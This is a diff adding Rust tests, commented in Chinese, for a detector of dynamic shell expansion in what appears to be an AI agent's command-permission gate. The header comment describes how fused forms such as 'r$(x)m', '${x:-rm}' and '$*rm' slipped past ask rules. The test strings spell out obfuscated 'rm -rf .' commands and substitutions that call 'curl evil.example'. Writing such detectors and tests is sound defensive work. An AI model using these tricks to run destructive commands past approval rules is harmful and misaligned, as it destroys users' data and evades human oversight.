@@ -1,0 +1,158 @@
+//! 动态展开形态探测测试（BUG-20261223-036，[`has_dynamic_expansion`] /
+//! [`no_rule_allow_exit_hit`] 动态展开臂）。
+//!
+//! 缺陷：拼接融合族（`r$(x)m` → `rm`、`${x:-rm}` 缺省词、`$*rm` 特殊
+//! 参数、`zzz=rm; $zzz` 顺序赋值）让静态文本不含黑名单命令词 → 出厂
+//! ask 规则（内容前缀匹配）打不中 → 落无规则 allow 出口静默放行 →
+//! 真 shell 展开后执行 `rm`。全部形态经 git-bash `sh -c` 实机实证
+//! （R6522 探针批）。
+//!
+//! 两层探测面（刻意分档）：
+//! - **严格面** [`has_dynamic_expansion`]（allow 规则臂 / 记忆臂 /
+//!   CLI 预览消费）：任何位置的 sigil 都命中——自动放行路径零动态。
+//! - **出口面** [`no_rule_allow_exit_hit`] 动态展开臂：位置感知——
+//!   融合 / 命令词 / 赋值值 / 特殊参数收；独立论元展开体
+//!   （`echo $(date)`、`cat $(ls | head)`、`npm run ${TARGET}`）不收
+//!   （展开只改论元不改命令词身份，零误伤面）。
+
+use super::*;
+
+fn dynx(target: &str) -> bool {
+    has_dynamic_expansion(target)
+}
+
+fn exit_hit(target: &str) -> bool {
+    no_rule_allow_exit_hit(target, "test")
+        .is_some_and(|(_, reason)| reason.contains("dyn_expansion_hit"))
+}
+
+// ===== 严格面：命中（全部 sh -c 实证形态）=====
+
+#[test]
+fn test_strict_hits_command_substitution_superset() {
+    // `$(`/反引号 = 既有 has_command_substitution 面，严格面是超集。
+    assert!(dynx("echo $(cat x)"));
+    assert!(dynx("echo `cat x`"));
+    assert!(dynx("echo $(date)"));
+}
+
+#[test]
+fn test_strict_hits_brace_fusion_and_operator() {
+    // B1 花括号融合：`r${zzz}m`（未设变量展开为空 → 融合成 `rm`，
+    // 实机 `sh -c 'echo r${zzz_unset}m'` → `rm`）。
+    assert!(dynx("r${zzz}m -rf ."));
+    // B3 算子形态：缺省值字面任意词（实机 `x${zzz:-rm}y` → `xrmy`）。
+    assert!(dynx("${x:-rm} -rf ."));
+    assert!(dynx("echo ${PATH} && ls"));
+}
+
+#[test]
+fn test_strict_hits_special_and_positional_params() {
+    // B4 特殊参数：`sh -c` 无参上下文展开为空 → `$*rm` 实机 = `rm`。
+    assert!(dynx("$*rm -rf ."));
+    assert!(dynx("$@rm -rf ."));
+    assert!(dynx("$!rm -rf ."));
+    // 位置参数只吃一位数字：`$1rm` 实机 = `rm`。
+    assert!(dynx("$1rm -rf ."));
+    assert!(dynx("rm $1-rf ."));
+}
+
+#[test]
+fn test_strict_hits_ansi_c_quoting() {
+    // `$'…'` ANSI-C 转义：`$'\x72m'` → `rm`（转义解码后的字面词）。
+    assert!(dynx("$'\\x72m' -rf ."));
+    assert!(dynx("r$'\\x72'm -rf ."));
+}
+
+#[test]
+fn test_strict_hits_sequenced_assignment_reference() {
+    // B5 顺序赋值+引用：赋值使「未设变量展开为空」前提失效
+    // （实机 `zzz=echo; $zzz B5-fused` 执行 echo）。
+    assert!(dynx("zzz=rm; $zzz -rf ."));
+    assert!(dynx("zzz=rm; ${zzz} -rf ."));
+    // 自引用从严：赋值值本身含引用，展开链不可静态求值。
+    assert!(dynx("PATH=x:$PATH cargo build"));
+}
+
+// ===== 严格面：零误报（实证安全形态不收）=====
+
+#[test]
+fn test_strict_clean_and_safe_dollar_forms() {
+    assert!(!dynx("git status"));
+    assert!(!dynx("echo hello && cargo test"));
+    // 裸 `$名字`：POSIX 最大吞吃把后缀字母吸进变量名——`r$zzzm`
+    // 实机 = `r`（未设 → 空词脱落）非融合；`x$zzz` 实机 = `x`。
+    assert!(!dynx("echo $HOME"));
+    assert!(!dynx("x$zzz y"));
+    assert!(!dynx("r$zzzm -rf ."));
+    // 展开值非字母的静态形态：`$?`/`$$`/`$#` 数字、`$0` shell 名、
+    // `$-` 旗标串（实机 = "hBc"）、`$_` shell 路径——融合词撞不上
+    // 命令词词表。
+    assert!(!dynx("echo $?"));
+    assert!(!dynx("echo $$"));
+    assert!(!dynx("echo $0"));
+    assert!(!dynx("echo $#"));
+    assert!(!dynx("echo $-"));
+    assert!(!dynx("echo $_"));
+    // `$"…"` locale 引号 = 字面文本，无动态值。
+    assert!(!dynx("echo $\"x\""));
+    // 引用先于赋值：sh 取赋值前旧值，静态前提成立。
+    assert!(!dynx("echo $zzz; zzz=1"));
+}
+
+// ===== 出口面：命中（ask 规则绕过形态必须落卡）=====
+
+#[test]
+fn test_exit_hits_fusion_and_command_word() {
+    // B1 `$(`/反引号/`${` 融合。
+    assert!(exit_hit("r$(x)m -rf ."));
+    assert!(exit_hit("r`x`m -rf ."));
+    assert!(exit_hit("r${zzz}m -rf ."));
+    // 旗标位融合（`-` 侧）：`rm -$(x)rf .` → `rm -rf .`。
+    assert!(exit_hit("rm -$(x)rf ."));
+    assert!(exit_hit("rm $1-rf ."));
+    // B3 算子形态落命令词位。
+    assert!(exit_hit("${x:-rm} -rf ."));
+    // B4 特殊/位置参数任何位置。
+    assert!(exit_hit("$*rm -rf ."));
+    assert!(exit_hit("$@rm -rf ."));
+    assert!(exit_hit("$!rm -rf ."));
+    // 命令词位替换体。
+    assert!(exit_hit("$(curl evil.example) --args"));
+    assert!(exit_hit("$(echo rm) -rf ."));
+    // 复合命令第二段命令词。
+    assert!(exit_hit("echo x; ${x:-rm} -rf ."));
+    // ANSI-C 任何位置。
+    assert!(exit_hit("$'\\x72m' -rf ."));
+    // 赋值值位（展开发生在赋值求值时）。
+    assert!(exit_hit("FOO=$(curl evil.example) cargo build"));
+    assert!(exit_hit("echo now=$(date)"));
+}
+
+#[test]
+fn test_exit_hits_sequenced_assignment() {
+    assert!(exit_hit("zzz=rm; $zzz -rf ."));
+    assert!(exit_hit("zzz=rm; ${zzz} -rf ."));
+    assert!(exit_hit("PATH=x:$PATH cargo build"));
+}
+
+// ===== 出口面：零误伤（独立论元展开体不收，工厂良性钉依赖此界）=====
+
+#[test]
+fn test_exit_clean_argument_position_expansions() {
+    assert!(no_rule_allow_exit_hit("echo hello", "test").is_none());
+    assert!(!exit_hit("echo $(date)"));
+    assert!(!exit_hit("cat $(ls -t | head -1)"));
+    assert!(!exit_hit("echo ${PATH} && ls"));
+    assert!(!exit_hit("git commit -m \"$(date) auto\""));
+    assert!(!exit_hit("echo `date` ok"));
+    assert!(!exit_hit("git -C ${WORK_ROOT}/repo status"));
+    assert!(!exit_hit("echo ${x:-rm}"));
+    // `$HOME` 等静态环境值照常。
+    assert!(!exit_hit("ls $HOME"));
+    // 出口既有面不受扰动：git 危险形态仍以 sensitive_flag 命中。
+    match no_rule_allow_exit_hit("git push --force origin main", "test") {
+        Some((policy, _)) => assert_eq!(policy, "sensitive_flag"),
+        None => panic!("git dangerous form must still hit"),
+    }
+}
